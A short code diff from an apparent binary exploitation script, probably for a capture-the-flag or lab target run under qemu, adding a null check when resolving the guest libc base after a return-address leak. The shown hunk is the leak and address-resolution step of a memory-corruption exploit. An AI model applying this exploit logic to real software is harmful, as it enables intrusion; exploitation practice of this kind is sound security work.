@@ -69,7 +69,10 @@ def attempt(libc):
     libc_bytes = echo[OFF_RIP:OFF_RIP + 6]
     if len(libc_bytes) < 6:
         p.kill(); os.close(m); os.close(s); return None, "libc leak short"
-    libc.address = libc_base(p.pid)   # ゲストの libc は qemu プロセスの maps から取る
+    libc_addr = libc_base(p.pid)      # ゲストの libc は qemu プロセスの maps から取る
+    if libc_addr is None:
+        p.kill(); os.close(m); os.close(s); return None, "no libc base"
+    libc.address = libc_addr
     if libc.address & 0xFFF:
         p.kill(); os.close(m); os.close(s); return None, f"base unaligned {hex(libc.address)}"
 
